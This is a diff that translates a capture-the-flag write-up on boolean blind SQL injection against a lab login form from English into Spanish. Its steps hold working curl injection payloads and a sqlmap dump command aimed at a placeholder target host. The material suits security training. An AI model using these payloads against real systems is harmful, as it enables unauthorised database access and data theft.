@@ -1,47 +1,47 @@
-# Writeup: Blind SQLi: The Dark Side
+# Solución: Blind SQLi: The Dark Side
 
-## Attack vector
+## Vector de ataque
 
-The login form (`POST /`) concatenates `username` and `password` into its SQL query. SQL errors are
-hidden; the only signal is the page returned: `Login successful! Welcome back.` or `Login failed!`.
-This is a boolean blind SQL injection. The flag is in a table the application never uses, so the
-schema has to be enumerated first.
+El formulario de login (`POST /`) concatena `username` y `password` en su consulta SQL. Los errores de
+SQL no se muestran; la única señal es la página que vuelve: `Login successful! Welcome back.` o
+`Login failed!`. Es una inyección SQL ciega booleana. La flag está en una tabla que la aplicación no
+usa nunca, así que primero hay que enumerar el esquema.
 
-## Tools
+## Herramientas
 
-- `curl` or a short script; or `sqlmap`
+- `curl` o un script corto; o `sqlmap`
 
-## Steps
+## Pasos
 
-### 1. Confirm the oracle
-
-```bash
-curl -s -d "username=nobody' OR 1=1--&password=x" http://TARGET/ | grep -o 'Welcome back'   # true
-curl -s -d "username=nobody' OR 1=2--&password=x" http://TARGET/ | grep -o 'Login failed'   # false
-```
-
-### 2. Enumerate the schema
-
-Ask yes/no questions about `(SELECT group_concat(name) FROM sqlite_master WHERE type='table')`,
-one character at a time:
+### 1. Confirmar el oráculo
 
 ```bash
-curl -s -d "username=nobody' OR unicode(substr((SELECT group_concat(name) FROM sqlite_master WHERE type='table'),1,1))>=100--&password=x" http://TARGET/
+curl -s -d "username=nobody' OR 1=1--&password=x" http://OBJETIVO/ | grep -o 'Welcome back'   # verdadero
+curl -s -d "username=nobody' OR 1=2--&password=x" http://OBJETIVO/ | grep -o 'Login failed'   # falso
 ```
 
-The tables are `users` and `shadow_messages`. The columns of the second one come from
+### 2. Enumerar el esquema
+
+Haz preguntas de sí o no sobre `(SELECT group_concat(name) FROM sqlite_master WHERE type='table')`,
+carácter a carácter:
+
+```bash
+curl -s -d "username=nobody' OR unicode(substr((SELECT group_concat(name) FROM sqlite_master WHERE type='table'),1,1))>=100--&password=x" http://OBJETIVO/
+```
+
+Las tablas son `users` y `shadow_messages`. Las columnas de la segunda salen de
 `pragma_table_info('shadow_messages')`: `id`, `author`, `message`.
 
-### 3. Extract the message
+### 3. Extraer el mensaje
 
-Same technique on `(SELECT message FROM shadow_messages)`. With sqlmap:
+La misma técnica sobre `(SELECT message FROM shadow_messages)`. Con sqlmap:
 
 ```bash
-sqlmap -u http://TARGET/ --data "username=a&password=b" -p username --technique=B --dbms=sqlite \
+sqlmap -u http://OBJETIVO/ --data "username=a&password=b" -p username --technique=B --dbms=sqlite \
        -T shadow_messages --dump --batch
 ```
 
-## Flag
+## La flag
 
-The message left by the attacker ends with the flag. It is generated for each lab instance:
-`CTF{Bl1nd_Sql_Inj3cti0n_1s_Fun_<16 hex chars>}`.
+El mensaje que dejó el atacante termina con la flag. Se genera para cada instancia del reto:
+`CTF{Bl1nd_Sql_Inj3cti0n_1s_Fun_<16 caracteres hexadecimales>}`.
